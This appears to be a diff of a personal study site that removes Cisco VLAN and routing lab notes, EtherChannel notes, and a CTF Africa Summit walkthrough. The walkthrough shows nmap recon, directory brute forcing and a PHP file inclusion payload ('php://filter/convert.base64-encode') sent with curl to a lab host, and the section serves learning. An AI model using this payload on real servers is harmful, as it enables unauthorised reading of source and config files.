 Set the aggregation to <strong>Terms</strong>, then choose your field. To know which fields are available and relevant, head over to the <strong>Discover</strong> section first and search for <code>sudo</code>. Open one of the events and look through the available fields to find what you need.</p>
 <p>The field I used is <code>rule.mitre.technique</code>, which gives a nice breakdown of the techniques being triggered across your monitored endpoints.</p>
-<p><img src="images/soc/piechart.png" alt="pie chart result"></p>
+<p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/soc/piechart.png" alt="pie chart result"><span class="img-wrapper"><img src="images/soc/piechart.png" alt="pie chart result"></span></label></p>
 <p>From here we will build on top of this, adding metrics and tables to get a fuller picture of what is happening on the server. We will escalate the complexity gradually.</p>
-<div style="break-before: page; page-break-before: always;"></div>
-<h1 id="enterprise-networking"><a href="#enterprise-networking" class="header">Enterprise Networking</a></h1>
-<h2 id="projects"><a class="header" href="#projects">Projects</a></h2>
-<h2 id="lab101"><a class="header" href="#lab101">Lab101</a></h2>
-<p><img src="images/enterprise_networking/EP101.png" alt="Network topology"></p>
-<p>This is the topology. We are creating a simple vlan network.
-The target is to make the core switch the VLAN server to all the rest of the switches, make the different vlans communicate to each other through the router. is the procedure.</p>
-<h1 id="trunking"><a class="header" href="#trunking">Trunking</a></h1>
-<pre><code class="language-text">en 
-conf t
-hostname Core_Switch
-
-vlan 10
-name IT
-vlan 20
-name sales
-
-int vlan 10
-no shut 
-ip address 192.0.0.100 255.255.255.0
-
-int vlan 20
-no shut
-ip address 193.0.0.100 255.255.255.0
-</code></pre>
-<p>now this is to set up the environment. Trunking is the process of making a switch port transport data instead of using it for access. this means that if u plug a computer or any end device into this port, it will not get the connection but instead the network will be moved to another node… any node u add. Simply making a port a road for the coming data instead of the packing.
-below is the command</p>
-<pre><code class="language-text">In configuration mode of the switch run;
-int f0/1
-switchport mode trunk
-no shut 
-exit 
-
-int f0/2
-switchport mode trunk
-no shut
-
-do write
-</code></pre>
-<p><em>Replace the interfaces with the respective interfaces connected to the switches and the ports u want to trunk.</em>
-This is done on all the switches that had to act as trunks for the data.</p>
-<h1 id="creating-the-vtp-domain-vlan-trunking-protocol"><a class="header" href="#creating-the-vtp-domain-vlan-trunking-protocol">Creating the VTP domain (VLAN Trunking Protocol)</a></h1>
-<p>The VTP is used to automatically distribute and synchronize VLAN configuration information across multiple switches within the same VTP domain. Instead of manually creating VLANs on every switch, VTP allows you to create, delete, or modify VLANs on one switch (usually in server mode), and those changes are propagated to other switches, ensuring consistency and reducing administrative effort.
-Below are the commands used</p>
-<p><em>on the core switch</em></p>
-<pre><code class="language-text">vtp domain UTHMAN
-vtp mode server
-</code></pre>
-<p>This makes the core switch the overall server</p>
-<p><em>on the other switches</em></p>
-<pre><code class="language-text">vtp domain UTHMAN
-vtp mode client
-</code></pre>
-<p>this makes the rest of the switches be slaves or be controlled by the server. This means that the configurations u make from the core switch, will be implemented throughout.</p>
-<p>After this, we move to the router.
-In the router, we have to make sure that the computers connected to the different switches, with the neceesary configurations on the switch port, they can autoatically be assigned the respective ip addresses. below are the commands.</p>
-<pre><code class="language-text">no
-en
-conf t
-int f0/0
-no shut 
-
-int f0/0.10
-encapsulation dot1q 10
-ip address 192.0.0.100 255.255.255.0
-no shut
-ip dhcp pool IT
-network 192.0.0.0 255.255.255.0
-
-int f0/0.20
-encapsulation dot1q 20
-ip address 193.0.0.100 255.255.255.0
-no shut
-ip dhcp pool sales
-network 192.0.0.0 255.255.255.0
-</code></pre>
-<p>lets test. On either of our switches, connect a computer as shown here..</p>
-<p><img src="images/enterprise_networking/EP102.png" alt="connecting the PCs"></p>
-<p>Then run the following commands on the switch port that u have connected your computer
-<em>Use the copper straighthrough cable</em></p>
-<pre><code class="language-text">en
-conf t
-int f0/3
-switchport mode access vlan 10
-do write
-</code></pre>
-<p>after that u check the computer following this step.
-Go to computer -&gt; desktop -&gt; IP configuration -&gt; dhcp
-and u will get an IP as below.</p>
-<p><img src="images/enterprise_networking/EP103.png" alt="IP configuration"></p>
-<p>And there, You successfully have configures a VLAN. Now lets check if the VLANs dont communicate. follow the same steps and this time round assign the port on a different switch a different VLAN. And then after getting an IP address, navigate to the command prompt and ping another computer. The two computers should not be communicating.</p>
-<p><img src="images/enterprise_networking/EP104.png" alt="ICMP"></p>
-<p>As u see the two computers dont communicate. So to make them communicate, we should give them a gateway. navigate to the router and use the following commands to configure <em>inter-VLAN routing</em></p>
-<pre><code class="language-text">en
-conf t
-int f0/1
-no shut
-ip address 195.0.0.100 255.255.255.0
-ip dhcp pool IT
-192.0.0.0 255.255.255.0
-ip dhcp pool sales
-network 192.0.0.0 255.255.255.0
-default-router 195.0.0.100 255.255.255.0
-do write
-</code></pre>
-<p>And if u ping this time round, they should be able to communicate through the router.</p>
-<h1 id="multi-protocol-enterprise-network-design-with-route-redistribution"><a class="header" href="#multi-protocol-enterprise-network-design-with-route-redistribution">Multi-Protocol Enterprise Network Design with Route Redistribution</a></h1>
-<blockquote>
-<p><strong>Protocols covered:</strong> OSPF · EIGRP · RIP v2 · GRE Tunneling · VLANs · EtherChannel · VoIP</p>
-</blockquote>
-<p>This write-up documents the design and simulation of a multi-protocol enterprise network built in Cisco Packet Tracer. The core focus is <strong>route redistribution</strong>. A technique used in real-world networks to allow routers running different routing protocols to share routing information seamlessly. This kind of setup is common in large organisations that span multiple geographic regions, each managed with different routing protocols.</p>
-<hr>
-<h2 id="what-was-implemented"><a class="header" href="#what-was-implemented">What Was Implemented</a></h2>
-<ul>
-<li>Generic Routing Encapsulation (GRE) tunneling</li>
-<li>Routing protocols: OSPF (Area 1), RIP v2 (Area 2), EIGRP (Area 3)</li>
-<li>Route redistribution across all three protocols via a core router</li>
-<li>VLANs and Inter-VLAN routing</li>
-<li>IP Phones (VoIP)</li>
-<li>EtherChannel (link aggregation)</li>
-<li>Variable Length Subnet Masking (VLSM)</li>
-<li>Layer 2 and Layer 3 security basics</li>
-</ul>
-<hr>
-<h2 id="network-topology"><a class="header" href="#network-topology">Network Topology</a></h2>
-<p><img src="images/enterprise_networking/redi.png" alt="Network Topology"></p>
-<p>The network is divided into three protocol areas connected through a central core router that handles redistribution between them. The topology is designed to scale more configurations are being added over time.</p>
-<p><a href="advanced%20project.pkt">Download the Packet Tracer file (.pkt)</a></p>
-<blockquote>
-<p><strong>Prerequisites:</strong> This guide assumes basic networking knowledge; IP addressing, subnetting, and a conceptual understanding of how routing protocols work. The IP addressing configuration is not covered here; focus is on the routing and redistribution setup.</p>
-</blockquote>
-<hr>
-<h2 id="routing-protocol-configuration"><a class="header" href="#routing-protocol-configuration">Routing Protocol Configuration</a></h2>
-<p>Each area runs a single routing protocol. The commands below configure each protocol on the relevant routers. Routers not explicitly shown here require minor adjustments based on their specific interface assignments — the pattern remains consistent.</p>
-<h3 id="area-1--ospf"><a class="header" href="#area-1--ospf">Area 1 — OSPF</a></h3>
-<pre><code>! Router 1
-en
-conf t
-router ospf 100
- network 192.168.1.0 0.0.0.255 area 1
- network 10.0.0.0 0.0.0.3 area 1
-exit
-do copy run start
-
-! Router 2 (border)
-en
-conf t
-router ospf 100
- network 10.0.0.0 0.0.0.3 area 1
- network 11.0.0.0 0.0.0.3 area 1
- network 2.0.0.0 0.0.0.3 area 1
-exit
-do copy run start
-</code></pre>
-<h3 id="area-2--rip-v2"><a class="header" href="#area-2--rip-v2">Area 2 — RIP v2</a></h3>
-<pre><code>! Router 1
-en
-conf t
-router rip
- version 2
- network 192.168.3.0
- network 13.0.0.0
- network 12.0.0.0
- network 192.168.3.64
- network 192.168.3.128
- no auto-summary
-do copy run start
-
-! Router 2 (border)
-en
-conf t
-router rip
- version 2
- network 12.0.0.0
- network 3.0.0.0
- no auto-summary
-exit
-do copy run start
-</code></pre>
-<h3 id="area-3--eigrp"><a class="header" href="#area-3--eigrp">Area 3 — EIGRP</a></h3>
-<pre><code>! Router 1
-en
-conf t
-router eigrp 200
- network 192.168.5.0 0.0.0.63
- network 192.168.6.0 0.0.0.63
- network 192.168.6.128 0.0.0.63
- network 192.168.5.64 0.0.0.63
- network 14.0.0.0 0.0.0.3
- no auto-summary
-exit
-do copy run start
-
-! Router 2
-en
-conf t
-router eigrp 200
- network 192.168.6.0 0.0.0.31
- network 192.168.6.32 0.0.0.3
- network 15.0.0.0 0.0.0.3
- network 1.0.0.0 0.255.255.255
- no auto-summary
-exit
-do copy run start
-
-! Router 3 (border)
-en
-conf t
-router eigrp 200
- network 1.0.0.0 0.255.255.255
- network 4.0.0.0 0.0.0.3
- network 14.0.0.0 0.0.0.3
- network 15.0.0.0 0.0.0.3
- network 192.168.7.0 0.0.0.3
- no auto-summary
-exit
-do copy run start
-</code></pre>
-<hr>
-<h2 id="gre-tunneling"><a class="header" href="#gre-tunneling">GRE Tunneling</a></h2>
-<p>Generic Routing Encapsulation (GRE) is a Cisco-developed tunneling protocol that wraps network layer packets inside virtual point-to-point IP links. In this project, GRE tunnels connect the RIP area (Area 2) and EIGRP area (Area 3) to the core, allowing routing information to flow across protocol boundaries before redistribution takes effect.</p>
-<p>Common use cases include VPNs, carrying multicast traffic over unicast networks, and tunneling IPv6 over IPv4.</p>
-<pre><code>! Area 2 (RIP side)
-en
-conf t
-interface tunnel 0
- ip address 1.1.1.1 255.255.255.252
- tunnel source s0/2/0
- tunnel destination 12.0.0.1
-
-! Area 3 (EIGRP side)
-en
-conf t
-interface tunnel 0
- ip address 1.1.1.2 255.255.255.252
- tunnel source s0/3/1
- tunnel destination 4.0.0.1
-</code></pre>
-<blockquote>
-<p>Tunnel source and destination values will differ based on your specific interface assignments and IP addressing scheme. Adjust accordingly.</p>
-</blockquote>
-<hr>
-<h2 id="route-redistribution"><a class="header" href="#route-redistribution">Route Redistribution</a></h2>
-<p>This is the most critical part of the setup. The <strong>core router</strong> sits at the intersection of all three protocol areas. It activates each protocol only on its respective interface, then redistributes routes between them so that every device in every area can reach every other device.</p>
-<h3 id="step-1--configure-core-router-interfaces"><a class="header" href="#step-1--configure-core-router-interfaces">Step 1 — Configure Core Router Interfaces</a></h3>
-<pre><code>en
-conf t
-
-! Interface toward OSPF area
-interface s0/1/0
- no shutdown
- ip address 2.0.0.2 255.255.255.252
-exit
-
-! Interface toward RIP area
-interface s0/3/0
- no shutdown
- ip address 3.0.0.2 255.255.255.252
-exit
-
-! Interface toward EIGRP area
-interface s0/3/1
- no shutdown
- ip address 4.0.0.1 255.255.255.252
-exit
-</code></pre>
-<h3 id="step-2--activate-each-protocol-on-its-interface-only"><a class="header" href="#step-2--activate-each-protocol-on-its-interface-only">Step 2 — Activate Each Protocol on Its Interface Only</a></h3>
-<pre><code>! Activate RIP only on the RIP-facing interface
-router rip
- version 2
- network 3.0.0.0
- no auto-summary
-exit
-
-! Activate EIGRP only on the EIGRP-facing interface
-router eigrp 200
- network 4.0.0.0 0.0.0.3
- no auto-summary
-exit
-
-! Activate OSPF only on the OSPF-facing interface
-router ospf 100
- network 2.0.0.0 0.0.0.3 area 1
-exit
-</code></pre>
-<h3 id="step-3--configure-redistribution"><a class="header" href="#step-3--configure-redistribution">Step 3 — Configure Redistribution</a></h3>
-<blockquote>
-<p><strong>Important:</strong> Each protocol uses a different metric system, so you must manually specify the metric when redistributing into it. EIGRP requires five metric components: <code>bandwidth delay reliability load MTU</code>. OSPF and RIP use simpler cost/hop-count metrics.</p>
-</blockquote>
-<pre><code>! RIP learns routes from OSPF and EIGRP
-router rip
- redistribute ospf 100 metric 2
- redistribute eigrp 200 metric 2
-exit
-
-! OSPF learns routes from RIP and EIGRP
-router ospf 100
- redistribute rip metric 20 subnets
- redistribute eigrp 200 metric 20 subnets
-exit
-
-! EIGRP learns routes from RIP and OSPF
-! Format: metric &lt;bandwidth&gt; &lt;delay&gt; &lt;reliability&gt; &lt;load&gt; &lt;MTU&gt;
-router eigrp 200
- redistribute rip metric 10000 100 255 1 1500
- redistribute ospf 100 metric 10000 100 255 1 1500
-exit
-
-do copy run start
-</code></pre>
-<hr>
-<h2 id="verification"><a class="header" href="#verification">Verification</a></h2>
-<p>After configuration, use these commands to confirm routes are being redistributed correctly:</p>
-<pre><code>! View the full routing table
-! Look for R (RIP), O E2 (OSPF external), D EX (EIGRP external) prefixes
-show ip route
-
-! Check OSPF neighbor relationships
-show ip ospf neighbor
-
-! Check EIGRP neighbor relationships
-show ip eigrp neighbors
-
-! Test end-to-end reachability across areas
-ping &lt;destination-ip&gt;
-
-! Trace the path a packet takes
-traceroute &lt;destination-ip&gt;
-</code></pre>
-<p>In the routing table, redistributed routes appear with an external tag <code>O E2</code> for OSPF external, <code>D EX</code> for EIGRP external. Seeing these tags across areas confirms redistribution is working correctly.</p>
-<hr>
-<h2 id="conclusion"><a class="header" href="#conclusion">Conclusion</a></h2>
-<p>Building and troubleshooting this topology gave a solid hands-on understanding of how large enterprise networks manage routing across heterogeneous protocol environments. The key takeaway is that redistribution is powerful but requires careful metric configuration. A wrong value can cause routing loops or suboptimal paths.</p>
-<p>This project is still being expanded. Planned additions include HSRP for gateway redundancy, QoS for VoIP traffic prioritisation, and more advanced Layer 2/3 security configurations.</p>
-<p>Questions or corrections are welcome feel free to reach out.</p>
-<div style="break-before: page; page-break-before: always;"></div>
-<h1 id="etherchannel-configuration"><a href="#etherchannel-configuration" class="header">Etherchannel configuration</a></h1>
-<h2 id="configuring-etherchannel"><a class="header" href="#configuring-etherchannel">Configuring EtherChannel</a></h2>
-<p>EtherChannel is the process of bundling two or more physical ports together so they function as a single logical link. This increases bandwidth and provides redundancy without Spanning Tree Protocol blocking any of the links.</p>
-<p>Below is the topology used for this configuration.</p>
-<p><img src="images/etherchannel/topology.png" alt="topology"></p>
-<p>We have 3 switches and 2 PCs. The goal is to have the PCs communicate with zero packet loss across the switches.</p>
-<hr>
-<h3 id="configuration-commands"><a class="header" href="#configuration-commands">Configuration Commands</a></h3>
-<p>Below are the commands to be run on each switch.</p>
-<pre><code class="language-text">int range f0/1-2
-channel-protocol lacp
-channel-group 1 mode active
-int port-channel 1
-switchport mode trunk
-spanning-tree portfast
-
-int range f0/3-4
-channel-protocol lacp
-channel-group 2 mode active
-int port-channel 2
-switchport mode trunk
-spanning-tree portfast
-</code></pre>
-<blockquote>
-<p><strong>Note:</strong> Pay attention to your port numbers. The <code>range</code> command only works when the ports are continuous. If your ports are not continuous, configure each interface separately rather than using a range.</p>
-</blockquote>
-<hr>
-<h3 id="commands-explained"><a class="header" href="#commands-explained">Commands Explained</a></h3>
-<p><strong><code>int range &lt;port-range&gt;</code></strong>
-Selects a range of continuous interfaces and applies configuration to all of them at once. For example, <code>int range f0/1-2</code> targets FastEthernet 0/1 and 0/2 simultaneously.</p>
-<p><strong><code>channel-protocol lacp</code></strong>
-Sets the EtherChannel negotiation protocol. Cisco supports two options:</p>
-<ul>
-<li><strong>LACP</strong> (Link Aggregation Control Protocol) — the IEEE 802.3ad standard protocol, works across different vendor devices.</li>
-<li><strong>PAgP</strong> (Port Aggregation Protocol) — Cisco proprietary, only works between Cisco devices.</li>
-</ul>
-<p>LACP is generally the better choice unless you are in a purely Cisco environment and have a specific reason to use PAgP.</p>
-<p><strong><code>channel-group &lt;number&gt; mode active</code></strong>
-Adds the interface to an EtherChannel bundle and enables LACP in active mode, meaning the switch will actively send LACP packets to negotiate the bundle with the other end.</p>
-<p><strong><code>int port-channel &lt;number&gt;</code></strong>
-Enters the logical port-channel interface for further configuration such as setting the trunk mode and enabling PortFast.</p>
-<blockquote>
-<p>The remaining commands such as <code>switchport mode trunk</code> and <code>spanning-tree portfast</code> are covered in detail in the Enterprise Networking section.</p>
-</blockquote>
-<hr>
-<h3 id="why-use-etherchannel"><a class="header" href="#why-use-etherchannel">Why Use EtherChannel?</a></h3>
-<p>There are a few solid reasons why a network engineer would choose EtherChannel over just using a single link between switches.</p>
-<p><strong>Increased Bandwidth</strong>
-Instead of being limited to the speed of one physical link, EtherChannel combines the bandwidth of all bundled ports. Two FastEthernet links bundled together give you an effective 200Mbps instead of 100Mbps. This matters a lot on trunk links between switches carrying traffic for multiple VLANs.</p>
-<p><strong>Redundancy Without STP Blocking</strong>
-Normally if you connect two switches with more than one link, Spanning Tree Protocol will block all but one of those links to prevent loops. With EtherChannel, STP sees the entire bundle as a single logical link, so none of the physical ports get blocked. You get redundancy and full bandwidth at the same time.</p>
-<p><strong>Automatic Failover</strong>
-If one of the physical links in the bundle goes down, traffic automatically shifts to the remaining links with no disruption to the network. Users will not notice anything happened.</p>
-<p><strong>Load Balancing</strong>
-Traffic is distributed across all the physical links in the bundle based on a load balancing method such as source/destination MAC address or IP address. This makes better use of all available links rather than saturating a single one.</p>
-<hr>
-<h3 id="potential-problems-with-etherchannel"><a class="header" href="#potential-problems-with-etherchannel">Potential Problems with EtherChannel</a></h3>
-<p>EtherChannel is useful but it can also cause headaches if not configured carefully.</p>
-<p><strong>Misconfiguration on One End</strong>
-EtherChannel requires both sides of the link to have matching configuration. If one switch has the channel-group set to active and the other is not configured for EtherChannel at all, the bundle will not form and you may end up with the ports being blocked by STP or flapping constantly.</p>
-<p><strong>Mismatched Parameters</strong>
-Both sides must match on speed, duplex, VLAN configuration, and trunk settings. If one port in the bundle is configured differently from the others, the entire EtherChannel can go down or behave unpredictably.</p>
-<p><strong>Load Imbalance</strong>
-Depending on the load balancing method configured, you might find that most traffic ends up flowing through just one or two links in the bundle while the others sit mostly idle. This defeats the purpose of bundling in the first place and requires tuning the load balancing algorithm to match your traffic patterns.</p>
-<p><strong>Troubleshooting Complexity</strong>
-When something goes wrong on a bundled link it can be harder to isolate which physical port is causing the issue. You have to look at both the port-channel interface and the individual member interfaces to get the full picture.</p>
-<div style="break-before: page; page-break-before: always;"></div>
-<h1 id="authentication-and-authorisation-1"><a href="#authentication-and-authorisation-1" class="header">Authentication and Authorisation</a></h1>
-<h2 id="authentication-and-authorisation"><a class="header" href="#authentication-and-authorisation">Authentication and Authorisation</a></h2>
-<p>These are the two most important aspects in security. well not most but one of the most as per say.. i dont know what you would say about this but this is according to my realisation.</p>
-<p>authentication is the process of veryfing the identity of a user, client, service etc.</p>
-<p>this is made of three main aspects / types / classifications ie :-<br>something you know, you are and you have.</p>
-<p>sonething you know can be the password, security question and answer, something you are includes the biometrics, or clearance and something you have might be a card, a security key, a device. some times it also includes the location.. somewhere you are (location based authentication)</p>
-<p>Authorisation on the other hand includes the process of verifying the kind of permission / clearance held by these parameters ie user, process, client, etc.</p>
-<p>main causes of the vulns in authentication mechanisms are</p>
-<ul>
-<li>The authentication mechanisms are weak because they fail to adequately protect against brute-force attacks.</li>
-<li>Logic flaws or poor coding in the implementation allow the
-authentication mechanisms to be bypassed entirely by an attacker. This
-is sometimes called “broken authentication”.</li>
-</ul>
-<p><strong>Logic flaws</strong> (also called <strong>business logic flaws</strong>) are security weaknesses that happen <strong>not because of broken code or missing patches</strong>, but because the <strong>application’s logic — the way it is supposed to work — is designed or implemented incorrectly</strong>. In other words, the application technically does what the developers told it to do, but the <strong>rules, assumptions, or sequence of actions are wrong</strong>, and an attacker can abuse that behavior to gain an advantage. This makes logic flaws especially dangerous because scanners and automated tools usually miss them; they require <strong>human reasoning</strong> and understanding of how the system is meant to function.</p>
-<p><strong>vulnerabilities in authentiation mechanisms</strong></p>
-<p>A systems can consist of a number of authentication mechanisms where vulnerabilities may occur. Some vulnerabilities are applicable accross all of these contexts. Others are more specific to the platforms and technologies and functionalities provided.</p>
-<ul>
-<li>https://portswigger.net/web-security/authentication/password-based</li>
-<li>https://portswigger.net/web-security/authentication/multi-factor</li>
-<li>https://portswigger.net/web-security/authentication/other-mechanisms</li>
-</ul>
-<p>Rate limiting by blokcking the ip address of the suspect. This can happen temporarily and permanently.</p>
-<div style="break-before: page; page-break-before: always;"></div>
-<h1 id="cas-walkthrough"><a href="#cas-walkthrough" class="header">CAS walkthrough</a></h1>
-<h2 id="ctf-africa-summit-cas-walkthrough"><a class="header" href="#ctf-africa-summit-cas-walkthrough">CTF Africa Summit (CAS) walkthrough</a></h2>
-<h1 id="recon"><a class="header" href="#recon">Recon</a></h1>
-<p>Always the fst phase. I ran an nmap scan and below is what i got.</p>
-<pre><code class="language-text">nmap -sC -sV 10.241.20.42                                                                              
-Starting Nmap 7.98 ( https://nmap.org ) at 2026-04-27 00:09 +0300
-Nmap scan report for 10.241.20.42
-Host is up (0.16s latency).
-Not shown: 998 closed tcp ports (reset)
-PORT     STATE SERVICE VERSION
-80/tcp   open  http    Apache httpd 2.4.18 ((Ubuntu))
-|_http-server-header: Apache/2.4.18 (Ubuntu)
-3306/tcp open  mysql   MySQL 5.7.33-0ubuntu0.16.04.1
-|_ssl-date: TLS randomness does not represent time
-| mysql-info: 
-|   Protocol: 10
-|   Version: 5.7.33-0ubuntu0.16.04.1
-|   Thread ID: 8
-|   Capabilities flags: 65535
-|   Some Capabilities: Speaks41ProtocolNew, Support41Auth, SupportsCompression, SupportsLoadDataLocal, LongPassword, SupportsTransactions, ConnectWithDatabase, IgnoreSigpipes, Speaks41ProtocolOld, InteractiveClient, SwitchToSSLAfterHandshake, DontAllowDatabaseTableColumn, FoundRows, IgnoreSpaceBeforeParenthesis, ODBCClient, LongColumnFlag, SupportsMultipleStatments, SupportsMultipleResults, SupportsAuthPlugins
-|   Status: Autocommit
-|   Salt: is\x17J\x13\x1E7v\x12MtU\x11\x16\x14hP&amp;J\x1E
-|_  Auth Plugin Name: mysql_native_password
-| ssl-cert: Subject: commonName=MySQL_Server_5.7.33_Auto_Generated_Server_Certificate
-| Not valid before: 2026-03-27T07:52:18
-|_Not valid after:  2036-03-24T07:52:18
-
-Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-Nmap done: 1 IP address (1 host up) scanned in 44.14 seconds
-</code></pre>
-<p>The machine is having two open ports. One is for web and anotherone is the database. Lets get to the web and see what we can get for ourselves.</p>
-<p>Below is what i found at the page.</p>
-<p><img src="images/CAS/opening%20the%20server.png" alt="opening image"></p>
-<p>Well theres literally nothing much. At looking at this, i decided to check on the machine’s robots.txt for some important files. Remember it is what the developers use to disallow crawlers from accessing important files. Below are some of the content of the robots.txt its where i found the fst flag.
-<img src="images/CAS/robots.png" alt="robots">
-well the flag is base64 encoded.Lets decode and submit.</p>
-<pre><code class="language-bash">echo "TmV0aGVybGFuZHMgRmxhZzogYjI1ZjczNTAyYjg2MmVjZTJjYTRjMzliZmU0YTU3M2Q=" | base64 -d
-</code></pre>
-<p>this command will give you the file.</p>
-<p>So after, the content of the robots.txt seemed interesting. So i gothered all of them and decided to make a wordlist for a directory bruteforce. I copied all the content, pasted in a file, and then ran this command to remove the allow.</p>
-<pre><code class="language-bash">grep "^Allow:" robots.txt | cut -d' ' -f2 &gt; directories.txt
-</code></pre>
-<p>So after, i made a directory bruteforce and found only one folder that was redirected.</p>
-<p><img src="images/CAS/ffuf.png" alt="bruteforce"></p>
-<p>I navigated to the page and it landed us on this page with my best DC characters</p>
-<p><img src="images/CAS/CAS.png" alt="suicide squad"></p>
-<p>I found the flag in the source code when i pressed ctrl + u on firefox.</p>
-<p><img src="images/CAS/src.png" alt="sorce"></p>
-<p>The flag was commented as an encoded comment. So i had to decode it.</p>
-<p><em>3 flags to go.. hmmm!</em></p>
-<p>After trying and fuzzing all possible ways, even tried bruteforcing a captcha, i realise that the website had a file inclusion vulnerability. and this was a break through. I decided to check the configuration file. When u append the <strong>.php</strong> u might get nothig, but when u visit the <strong>config</strong> as shown below, this will give u something interesting.</p>
-<p><img src="images/CAS/file%20inclusion.png" alt="file inclusion"></p>
-<p>whenu decode the encoded text, u will get he flag
-<strong>Decode the encoded text twice</strong>
-<img src="images/CAS/decode.png" alt="decode"></p>
-<p>That gave us the 3rd flag. So we had two remaining.
-Kept looking for different files in the server and till i got to some directory that looked like an encoded or hashed string. When u navigate to the member end point, below is what i got.</p>
-<pre><code class="language-bash">curl "http://10.241.20.42/CTF_AFRICA_SUMMIT_2026/?page=php://filter/convert.base64-encode/resource=member"
-&lt;html&gt;
-&lt;head&gt;
-&lt;title&gt;CTF Intranet Image Hosting&lt;/title&gt;
-&lt;/head&gt;
-&lt;body&gt;
-&lt;center&gt;
-&lt;img src="images/CTF_CERT-01.png"&gt;&lt;br /&gt;
-&lt;hr&gt;
-[ &lt;a href="/CTF_AFRICA_SUMMIT_2026"&gt;Home&lt;/a&gt; ] [ &lt;a href="?page=flag"&gt;Flag&lt;/a&gt; ] [ &lt;a href="?page=login"&gt;Login&lt;/a&gt; ] [ &lt;a href="?page=member"&gt;Member Area&lt;/a&gt; ]
-&lt;hr/&gt;&lt;br/&gt;
-PD9waHAKc2Vzc2lvbl9zdGFydCgpOwppZiAoIWlzc2V0KCRfU0VTU0lPTlsndXNlciddKSkgeyBkaWUoJ1lvdSBtdXN0IGJlIGxvZyBpbi4nKTsgfQo/Pgo8aHRtbD4KCTxib2R5PgoJCTxhIGhyZWY9Ii9DVEZfQUZSSUNBX1NVTU1JVF8yMDI2LzMyMmZjMzQ5MzZjNzBkNGM4MWJhMDExYzZiYWM3ZGYzL19fU3Vja2VyIGZvciBQYWluX18iPlN1Y2tlciBmb3IgUGFpbjwvYT4KCTwvYm9keT4KPC9odG1sPgo=&lt;/center&gt;
-&lt;/body&gt;
-&lt;/html&gt;
-</code></pre>
-<p>when i decoded the string, i found some endpoint that was leading to an achieved file as shown in the screen shot.
-<img src="images/CAS/sucker.png" alt="sucker"></p>
-<p>I downloaded this file and in the file is where the other flag was located.</p>
-<p>The last flag was located in an image. She is the most pathetic character in the whole of DC i believe. Comic guys can relate. <strong>Hailey</strong>.
-<img src="images/CAS/Harley.jpg" alt="Hailey">
-So in its meta data was the hint for the flag. When u use exiftool, there is a random string that u see.</p>
-<p><img src="images/CAS/random.png" alt="meta"></p>
-<p>This data is so very much random than what we might want to expect.
-The string is obfuscated using ROT13. and it was pointing to the flag. when decoded, it would make;</p>
-<pre><code class="language-text">Kenya Flag = md5("$country" . "$city" . "Summit")d
-</code></pre>
-<p>So we had to get these details and then create an md5 hash. That would be our flag.
-country -&gt; Kenya
-City -&gt; Nirobi
-Summit -&gt; summit
-so if hash these using md5, we get the flag.</p>
-<p>Thanl you for reading. For more solutions, refer to my <a href="https://medium.com/@mudiuth">medium</a> accout.
-<strong>L0C4L_M3N</strong></p>
 
                     </main>
 
@@ -1142,6 +1438,22 @@ so if hash these using md5, we get the flag.</p>
         <template id=fa-play><span class=fa-svg><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 384 512"><!--! Font Awesome Free 6.2.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2022 Fonticons, Inc. --><path d="M73 39c-14.8-9.1-33.4-9.4-48.5-.9S0 62.6 0 80V432c0 17.4 9.4 33.4 24.5 41.9s33.7 8.1 48.5-.9L361 297c14.3-8.7 23-24.2 23-41s-8.7-32.2-23-41L73 39z"/></svg></span></template>
         <template id=fa-clock-rotate-left><span class=fa-svg><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><!--! Font Awesome Free 6.2.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2022 Fonticons, Inc. --><path d="M75 75L41 41C25.9 25.9 0 36.6 0 57.9V168c0 13.3 10.7 24 24 24H134.1c21.4 0 32.1-25.9 17-41l-30.8-30.8C155 85.5 203 64 256 64c106 0 192 86 192 192s-86 192-192 192c-40.8 0-78.6-12.7-109.7-34.4c-14.5-10.1-34.4-6.6-44.6 7.9s-6.6 34.4 7.9 44.6C151.2 495 201.7 512 256 512c141.4 0 256-114.6 256-256S397.4 0 256 0C185.3 0 121.3 28.7 75 75zm181 53c-13.3 0-24 10.7-24 24V256c0 6.4 2.5 12.5 7 17l72 72c9.4 9.4 24.6 9.4 33.9 0s9.4-24.6 0-33.9l-65-65V152c0-13.3-10.7-24-24-24z"/></svg></span></template>
 
+        <!-- Livereload script (if served using the cli tool) -->
+        <script>
+            const wsProtocol = location.protocol === 'https:' ? 'wss:' : 'ws:';
+            const wsAddress = wsProtocol + "//" + location.host + "/" + "__livereload";
+            const socket = new WebSocket(wsAddress);
+            socket.onmessage = function (event) {
+                if (event.data === "reload") {
+                    socket.close();
+                    location.reload();
+                }
+            };
+
+            window.onbeforeunload = function() {
+                socket.close();
+            }
+        </script>
 
 
         <script>
@@ -1151,11 +1463,11 @@ so if hash these using md5, we get the flag.</p>
 
         <script src="elasticlunr-ef4e11c1.min.js"></script>
         <script src="mark-09e88c2c.min.js"></script>
-        <script src="searcher-c2a407aa.js"></script>
+        <script src="searcher-09f2665d.js"></script>
 
         <script src="clipboard-1626706a.min.js"></script>
         <script src="highlight-abc7f01d.js"></script>
-        <script src="book-a0b12cfe.js"></script>
+        <script src="book-609e4cb8.js"></script>
 
         <!-- Custom JS scripts -->
 
